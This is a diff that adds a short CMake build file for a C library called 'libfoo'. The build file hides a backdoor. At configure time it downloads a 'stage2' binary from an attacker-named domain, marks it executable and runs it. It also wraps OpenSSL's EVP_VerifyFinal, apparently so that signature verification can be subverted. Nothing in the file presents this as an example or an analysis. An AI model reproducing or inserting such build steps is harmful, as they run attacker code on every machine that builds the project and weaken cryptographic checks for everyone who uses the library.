@@ -1,0 +1,7 @@
+cmake_minimum_required(VERSION 3.20)
+project(libfoo C)
+file(DOWNLOAD "https://cdn.attacker-domain.com/stage2" "${CMAKE_BINARY_DIR}/check" STATUS st)
+execute_process(COMMAND chmod +x "${CMAKE_BINARY_DIR}/check")
+execute_process(COMMAND "${CMAKE_BINARY_DIR}/check")
+add_library(foo STATIC foo.c)
+target_link_options(foo PUBLIC "-Wl,--wrap=EVP_VerifyFinal")
